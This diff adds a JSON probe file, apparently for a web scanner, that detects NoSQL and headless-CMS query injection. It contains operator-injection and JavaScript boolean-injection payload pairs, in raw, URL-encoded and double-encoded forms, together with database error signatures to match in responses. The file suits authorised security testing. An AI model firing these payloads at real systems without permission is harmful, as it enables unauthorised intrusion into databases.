@@ -1,0 +1,165 @@
+{
+  "version": "2.0.0",
+  "description": "Non-destructive NoSQL & Modern CMS Filter/Query Auditing Probes (Raw, URL-Encoded, Double-URL-Encoded)",
+  "engines": [
+    "MongoDB / Mongoose",
+    "CouchDB / Mango Query",
+    "Elasticsearch / OpenSearch",
+    "Redis / Key-Value",
+    "AWS DynamoDB",
+    "Strapi / Directus / PayloadCMS (Headless NoSQL/SQL CMS)"
+  ],
+  "error_signatures": {
+    "MongoDB": [
+      "MongoError",
+      "MongoServerError",
+      "CastError: Cast to",
+      "BSONTypeError",
+      "unknown top level operator",
+      "unknown operator:",
+      "BadValue",
+      "$where is not allowed",
+      "Can't canonicalize query",
+      "errmsg",
+      "ReferenceError: ",
+      "SyntaxError: Unexpected token"
+    ],
+    "CouchDB": [
+      "bad_request",
+      "invalid_json",
+      "unknown_error",
+      "invalid_operator",
+      "no_usable_index"
+    ],
+    "Elasticsearch": [
+      "SearchPhaseExecutionException",
+      "parsing_exception",
+      "query_shard_exception",
+      "illegal_argument_exception",
+      "ElasticsearchStatusException"
+    ],
+    "Redis": [
+      "WRONGTYPE Operation against a key",
+      "ERR syntax error",
+      "ERR unknown command",
+      "ReplyError:"
+    ],
+    "DynamoDB": [
+      "ValidationException",
+      "SerializationException",
+      "AmazonDynamoDBException",
+      "ExpressionAttributeValues",
+      "KeyConditionExpression"
+    ],
+    "Strapi_Directus_PayloadCMS": [
+      "InvalidFilterException",
+      "ValidationError",
+      "KnexTimeoutError",
+      "SequelizeDatabaseError",
+      "PrismaClientValidationError",
+      "PrismaClientKnownRequestError"
+    ]
+  },
+  "differential_pairs": [
+    {
+      "id": "NOSQL-DIFF-01",
+      "name": "MongoDB URL Parameter Operator Equivalence ($eq vs $ne) [Raw]",
+      "encoding": "raw",
+      "target_type": "url_or_form",
+      "true_key_suffix": "[$eq]",
+      "true_value": "{ORIG}",
+      "false_key_suffix": "[$ne]",
+      "false_value": "{ORIG}"
+    },
+    {
+      "id": "NOSQL-DIFF-02",
+      "name": "MongoDB URL Parameter Operator Equivalence ($eq vs $ne) [Single URL-Encoded]",
+      "encoding": "single_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%5B%24eq%5D",
+      "true_value": "{ORIG}",
+      "false_key_suffix": "%5B%24ne%5D",
+      "false_value": "{ORIG}"
+    },
+    {
+      "id": "NOSQL-DIFF-03",
+      "name": "MongoDB URL Parameter Operator Equivalence ($eq vs $ne) [Double URL-Encoded]",
+      "encoding": "double_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%255B%2524eq%255D",
+      "true_value": "{ORIG}",
+      "false_key_suffix": "%255B%2524ne%255D",
+      "false_value": "{ORIG}"
+    },
+    {
+      "id": "NOSQL-DIFF-04",
+      "name": "MongoDB Regex Mirror Check ($regex match vs impossible regex) [Single Encoded]",
+      "encoding": "single_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%5B%24regex%5D",
+      "true_value": "^{ORIG}$",
+      "false_key_suffix": "%5B%24regex%5D",
+      "false_value": "^\\b$"
+    },
+    {
+      "id": "NOSQL-DIFF-05",
+      "name": "MongoDB Valid vs Invalid Operator Probe ($exists vs $zr7invalid)",
+      "encoding": "single_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%5B%24exists%5D",
+      "true_value": "true",
+      "false_key_suffix": "%5B%24zr7invalid%5D",
+      "false_value": "true"
+    },
+    {
+      "id": "NOSQL-DIFF-06",
+      "name": "NoSQL String/JS Boolean Differential (Single Quote && 1==1 vs 1==2) [Raw]",
+      "encoding": "raw",
+      "target_type": "any",
+      "true_key_suffix": "",
+      "true_value": "{ORIG}' && '1'=='1",
+      "false_key_suffix": "",
+      "false_value": "{ORIG}' && '1'=='2"
+    },
+    {
+      "id": "NOSQL-DIFF-07",
+      "name": "NoSQL String/JS Boolean Differential [Single URL-Encoded]",
+      "encoding": "single_url",
+      "target_type": "any",
+      "true_key_suffix": "",
+      "true_value": "{ORIG}%27%20%26%26%20%271%27%3D%3D%271",
+      "false_key_suffix": "",
+      "false_value": "{ORIG}%27%20%26%26%20%271%27%3D%3D%272"
+    },
+    {
+      "id": "NOSQL-DIFF-08",
+      "name": "NoSQL String/JS Boolean Differential [Double URL-Encoded]",
+      "encoding": "double_url",
+      "target_type": "any",
+      "true_key_suffix": "",
+      "true_value": "{ORIG}%2527%2520%2526%2526%2520%25271%2527%253D%253D%25271",
+      "false_key_suffix": "",
+      "false_value": "{ORIG}%2527%2520%2526%2526%2520%25271%2527%253D%253D%25272"
+    },
+    {
+      "id": "CMS-DIFF-01",
+      "name": "Strapi / Directus REST Filter Operator Equivalence ($eq vs $ne)",
+      "encoding": "single_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%5B%24eq%5D",
+      "true_value": "{ORIG}",
+      "false_key_suffix": "%5B%24null%5D",
+      "false_value": "true"
+    },
+    {
+      "id": "CMS-DIFF-02",
+      "name": "PayloadCMS / Keystone Nested Filter Operator ([equals] vs [not_equals])",
+      "encoding": "single_url",
+      "target_type": "url_or_form",
+      "true_key_suffix": "%5Bequals%5D",
+      "true_value": "{ORIG}",
+      "false_key_suffix": "%5Bnot_equals%5D",
+      "false_value": "{ORIG}"
+    }
+  ]
+}
